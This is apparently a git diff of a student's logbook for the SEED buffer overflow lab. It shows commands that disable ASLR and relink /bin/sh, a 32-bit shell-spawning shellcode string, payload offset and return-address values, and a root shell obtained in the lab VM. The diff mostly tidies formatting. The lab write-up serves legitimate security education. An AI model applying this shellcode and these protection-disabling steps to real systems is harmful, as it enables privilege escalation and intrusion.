@@ -1,11 +1,13 @@
-#Loogbook 5- Buffer Overfflow Attack Lab
+# Loogbook 5- Buffer Overfflow Attack Lab
 
-##Lab set up
+## Lab set up
+
 disable randoom address allocation for the start of the stack and heap using: sudo sysctl -w kernel.randomize_va_space=0
 change sh to zsh: sudo ln -sf /bin/zsh /bin/sh
 
 
-##Task 1
+## Task 1
+
 ```bash
 [10/15/25]seed@VM:~/.../shellcode$ make
 gcc -m32 -z execstack -o a32.out call_shellcode.c
@@ -18,7 +20,7 @@ $
 Both shellcodes open an iteractive shell in the terminal.
 
 
-##Task2
+## Task2
 
 Altered L1 in makefile to 100+8*4
 ``` bash
@@ -139,6 +141,7 @@ $3 = 140
 ##Task 3
 
 Modify the values in the exploit.py:
+
 shellcode= (
   "\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f"
   "\x62\x69\x6e\x89\xe3\x50\x53\x89\xe1\x31"
@@ -148,11 +151,14 @@ shellcode= (
 
 
 start = 517-len(shellcode) (place the shell in the beginning of the stack)
+
 content[start:start + len(shellcode)] = shellcode
 
-# Decide the return address value
-# and put it somewhere in the payload
+Decide the return address value
+and put it somewhere in the payload
+
 ret    =  0xffffca58 + 400
+
 offset = 144
 
 ``` bash
@@ -163,11 +169,8 @@ Input size: 517
 root
 
 ```
-We placed the shellcode in the beginning of the stack of the process, and the rest we fill with NOPs the remaining addresses so it is easier to land in the shellcode address.
-Once the program lands in the sheellcode address and since the program as root access it opens up a root shell.
-
-We placed the shellcode in the begining of the stack of the process, and the rest we fill with NOPs the remaining addresses so it is easier to land in the shellcode address.
-Once the program lands in the sheellcode address and since the program as root access it opens up a root shell.
+We placed the shellcode in the begining of the stack of the process, and the rest we fill with NOPs the remaining addresses so it is easier to land in the shellcode return address.
+Once the program lands in the sheellcode return address and since the program as root access it opens up a root shell.
 
 ## Question 2
 
